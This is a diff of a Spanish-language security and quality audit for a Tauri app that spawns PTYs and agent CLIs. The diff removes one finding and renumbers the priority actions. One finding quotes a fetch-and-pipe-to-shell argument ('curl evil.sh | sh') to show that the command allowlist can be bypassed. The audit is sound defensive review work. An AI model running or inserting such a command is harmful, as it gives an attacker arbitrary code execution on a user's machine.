@@ -31,14 +31,13 @@ El proyecto está **sano en lo fundamental**: el pipeline de calidad está 100% 
 
 ## Acciones prioritarias (deduplicadas, mayor impacto primero)
 
-1. **Confinar `run_agent_oneshot`** — validar `system_prompt_path`/`cwd` contra el directorio del run. *(H-1 backend)*
-2. **Añadir un comando real de cancelación de CLI** y matar el *grupo* de procesos (setsid + kill de grupo), no solo el hijo directo. *(M-6 backend)*
-3. **Sanear el path de drop de texto plano** — `terminal-drop.ts:128-140` escribe newlines crudos al PTY; reusar `formatPathsForShell` que ya existe en el mismo archivo. *(H-2 frontend)*
-4. **Hacer flush de los guardados con debounce antes de `app_exit`** — el path de quit no espera `flushSave`/`flushSaveWorkspaces`/notes-debounce. *(H-1 frontend)*
-5. **Reap de procesos PTY** — llamar `child.wait()` en el shutdown del reader thread para evitar acumulación de zombies. *(M-3 backend)*
-6. **Convertir comandos síncronos bloqueantes a `async` + `spawn_blocking`** — `pty_write`/`pty_resize`/`prompt_*` congelan toda la app si un PTY se satura. *(M-4 backend)*
-7. **Dejar de pasar prompts por argv** — visibles en `ps`, y rompen con `E2BIG` en prompts grandes; usar stdin o `@file`. Añadir `--` antes del argumento posicional. *(M-1/M-7 backend)*
-8. **Añadir tests al ciclo de vida de PTY y a `capture.rs`** (0 tests) y un paso de `tauri build` + `cargo audit`/`pnpm audit` en CI. *(High tests/CI)*
+1. **Añadir un comando real de cancelación de CLI** y matar el *grupo* de procesos (setsid + kill de grupo), no solo el hijo directo. *(M-6 backend)*
+2. **Sanear el path de drop de texto plano** — `terminal-drop.ts:128-140` escribe newlines crudos al PTY; reusar `formatPathsForShell` que ya existe en el mismo archivo. *(H-2 frontend)*
+3. **Hacer flush de los guardados con debounce antes de `app_exit`** — el path de quit no espera `flushSave`/`flushSaveWorkspaces`/notes-debounce. *(H-1 frontend)*
+4. **Reap de procesos PTY** — llamar `child.wait()` en el shutdown del reader thread para evitar acumulación de zombies. *(M-3 backend)*
+5. **Convertir comandos síncronos bloqueantes a `async` + `spawn_blocking`** — `pty_write`/`pty_resize`/`prompt_*` congelan toda la app si un PTY se satura. *(M-4 backend)*
+6. **Dejar de pasar prompts por argv** — visibles en `ps`, y rompen con `E2BIG` en prompts grandes; usar stdin o `@file`. Añadir `--` antes del argumento posicional. *(M-1 backend)*
+7. **Añadir tests al ciclo de vida de PTY y a `capture.rs`** (0 tests) y un paso de `tauri build` + `cargo audit`/`pnpm audit` en CI. *(High tests/CI)*
 
 ---
 
@@ -49,8 +48,7 @@ El proyecto está **sano en lo fundamental**: el pipeline de calidad está 100% 
 **Sin hallazgos críticos.** SQL 100% parametrizado, sin interpolación de shell, sin superficie de ataque remota.
 
 #### Alto
-- **H-1. Lectura arbitraria de archivos + ejecución con cwd arbitrario vía `run_agent_oneshot`** — `system_prompt_path`, `cwd`, `model` y `user_input` se aceptan sin la validación estricta que sí usan otros comandos del directorio de runs. Un webview comprometido podría leer secretos y correr un agente en cualquier directorio.
-- **H-2. El allowlist de `pty_spawn` es teatro de seguridad** — `pty.rs:24,229-249`. `is_allowed_command` solo revisa el basename y `validate_args` solo limita longitud/NUL: `args: ["-c", "curl evil.sh | sh"]` se acepta. Es ejecución arbitraria de código; debería documentarse como riesgo aceptado, no presentarse como mitigación.
+- **H-1. El allowlist de `pty_spawn` es teatro de seguridad** — `pty.rs:24,229-249`. `is_allowed_command` solo revisa el basename y `validate_args` solo limita longitud/NUL: `args: ["-c", "curl evil.sh | sh"]` se acepta. Es ejecución arbitraria de código; debería documentarse como riesgo aceptado, no presentarse como mitigación.
 
 #### Medio
 - **M-1.** Prompts y system prompts completos pasados por argv → visibles en `ps` para todo proceso local; además latente `E2BIG` con prompts grandes.
@@ -59,12 +57,11 @@ El proyecto está **sano en lo fundamental**: el pipeline de calidad está 100% 
 - **M-4.** I/O bloqueante en comandos síncronos corre en el main thread → congela toda la app si un PTY se satura o una búsqueda es grande. `commands.rs:27-62`, `db.rs:529-569`, `open.rs:23-34`.
 - **M-5.** `import_user_path` corre un shell de login *interactivo* sin timeout antes de arrancar Tauri → un `.zshrc` que bloquea impide abrir la ventana. `lib.rs:51-56`.
 - **M-6.** El kill por timeout alcanza solo al proceso CLI directo; los grandchildren (p. ej. un `cargo build` lanzado por el agente) sobreviven detached.
-- **M-7.** Los archivos de capability por ventana implican un scoping de comandos que no existe: los comandos custom están en el `invoke_handler` global, así que la ventana "read-only" puede invocar `pty_spawn`/`run_agent_oneshot`. `capabilities/*.json`, `lib.rs`.
+- **M-7.** Los archivos de capability por ventana implican un scoping de comandos que no existe: los comandos custom están en el `invoke_handler` global, así que la ventana "read-only" puede invocar `pty_spawn`. `capabilities/*.json`, `lib.rs`.
 - **M-8.** Aplicación de migración + registro de versión no son transaccionales → un crash entre ambas deja la migración aplicada sin registrar. Latente hoy (migración 1 es idempotente). `db.rs:83-97`.
 
 #### Bajo
 - **L-1.** Escape de `LIKE` incompleto en `search_prompts` (`%` sí, `_`/`\` no). `db.rs:331`.
-- **L-2.** `write_atomic` no hace fsync (a pesar del doc) ni usa nombre temporal único → dos escritores concurrentes pueden mezclar contenido. `shared_fs.rs`.
 - **L-3.** `age_ms: i64::MAX` serializado a JS excede `Number.MAX_SAFE_INTEGER`.
 - **L-4.** Install de hooks: rompe en Windows (usa solo `HOME`) y no escapa comillas en el path del binario. `db.rs:615,742`.
 - **L-5.** `fs_validate_path`/`open_*` son oráculos de filesystem sin restricción de ubicación (abren cualquier archivo legible). `commands.rs:88`, `open.rs:107`.
